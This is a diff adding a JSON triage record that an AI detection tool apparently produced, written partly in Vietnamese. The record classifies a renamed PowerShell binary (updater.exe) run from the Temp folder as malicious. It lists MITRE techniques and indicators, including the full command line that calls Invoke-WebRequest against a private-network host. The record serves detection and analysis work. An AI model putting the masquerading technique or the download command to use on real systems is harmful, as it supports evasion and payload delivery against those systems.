@@ -1,0 +1,63 @@
+{
+  "model": "gemini-3.1-flash-lite",
+  "seed_key": "DESKTOP-6QEU3ND|{34310ace-0e5b-6b04-a600-000000000d00}",
+  "seed_score": 10,
+  "usage": {
+    "input_tokens": 6621,
+    "output_tokens": 1647
+  },
+  "verdict": "malicious",
+  "confidence": "high",
+  "summary": "Process updater.exe được phát hiện là một bản sao đã đổi tên của PowerShell, được thực thi từ thư mục Temp. Tiến trình này thực hiện kết nối mạng tới một địa chỉ IP nội bộ để tải xuống nội dung, đây là hành vi điển hình của kỹ thuật tải xuống mã độc.",
+  "attack_chain": [
+    "P5 thực thi P6 (một bản sao đã đổi tên của PowerShell) từ thư mục Temp.",
+    "P6 thực hiện lệnh PowerShell để kết nối tới 192.168.150.1:8000 nhằm truy xuất tài nguyên từ xa."
+  ],
+  "benign_explanations": [
+    "Các quản trị viên hệ thống đôi khi sao chép và đổi tên các tệp nhị phân để thực hiện các tác vụ tự động hóa, tuy nhiên việc chạy từ thư mục Temp thường không phải là hành vi quản trị tiêu chuẩn."
+  ],
+  "techniques": [
+    {
+      "id": "T1036.003",
+      "name": "Masquerading: Rename System Utilities",
+      "evidence": "P6 (updater.exe) có cùng sha256 với powershell.exe nhưng được đổi tên."
+    },
+    {
+      "id": "T1204.002",
+      "name": "User Execution: Malicious File",
+      "evidence": "Thực thi tệp thực thi từ thư mục người dùng ghi được (Temp)."
+    },
+    {
+      "id": "T1105",
+      "name": "Ingress Tool Transfer",
+      "evidence": "P6 thực hiện kết nối tới địa chỉ IP 192.168.150.1 trên cổng 8000."
+    }
+  ],
+  "iocs": [
+    {
+      "type": "file_path",
+      "value": "C:\\Users\\REM\\AppData\\Local\\Temp\\updater.exe",
+      "process": "P6",
+      "note": "Tệp thực thi độc hại được đổi tên từ PowerShell.",
+      "grounded": true,
+      "specific": true
+    },
+    {
+      "type": "command_line",
+      "value": "\"C:\\Users\\REM\\AppData\\Local\\Temp\\updater.exe\" -c \"Invoke-WebRequest http://192.168.150.1:8000 -UseBasicParsing | Out-Null\"",
+      "process": "P6",
+      "note": "Câu lệnh dùng để tải xuống tài nguyên từ xa.",
+      "grounded": true,
+      "specific": true
+    },
+    {
+      "type": "ip",
+      "value": "192.168.150.1",
+      "process": "P6",
+      "note": "Địa chỉ IP đích của kết nối mạng.",
+      "grounded": true,
+      "specific": true
+    }
+  ],
+  "warnings": []
+}
